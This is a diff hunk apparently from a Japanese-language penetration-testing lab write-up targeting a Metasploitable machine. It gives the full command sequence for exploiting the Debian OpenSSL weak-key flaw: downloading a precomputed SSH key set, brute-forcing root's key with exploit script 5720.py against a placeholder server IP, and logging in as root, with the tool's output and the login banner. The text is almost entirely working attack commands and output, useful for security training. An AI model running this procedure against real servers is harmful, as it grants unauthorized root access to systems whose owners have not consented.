@@ -18,9 +18,31 @@ mv 5720 5720.py
 wget https://github.com/g0tmi1k/debian-ssh/raw/master/common_keys/debian_ssh_rsa_2048_x86.tar.bz2
 tar jfx debian_ssh_rsa_2048_x86.tar.bz2
 
-// 攻撃
+// 鍵リストを使用し総当り
 python 5720.py rsa/2048/ [対象サーバIP] root
 
 // 結果
+Key Found in file: 57c3115d77c56390332dc5c49978627a-5429
+Execute: ssh -lroot -p22 -i rsa/2048//57c3115d77c56390332dc5c49978627a-5429 [対象サーバIP]
+
+Tested 21671 keys | Remaining 11097 keys | Aprox. Speed 11/sec
+
+// 対象サーバにSSHログインを実行
+ssh -lroot -p22 -i rsa/2048//57c3115d77c56390332dc5c49978627a-5429 [対象サーバIP]
+
+Last login: Thu Oct 17 00:05:45 2019 from :0.0
+Linux metasploitable 2.6.24-16-server #1 SMP Thu Apr 10 13:58:00 UTC 2008 i686
+
+The programs included with the Ubuntu system are free software;
+the exact distribution terms for each program are described in the
+individual files in /usr/share/doc/*/copyright.
+
+Ubuntu comes with ABSOLUTELY NO WARRANTY, to the extent permitted by
+applicable law.
+
+To access official Ubuntu documentation, please visit:
+http://help.ubuntu.com/
+
+// rootでのログイン成功
 
 ```
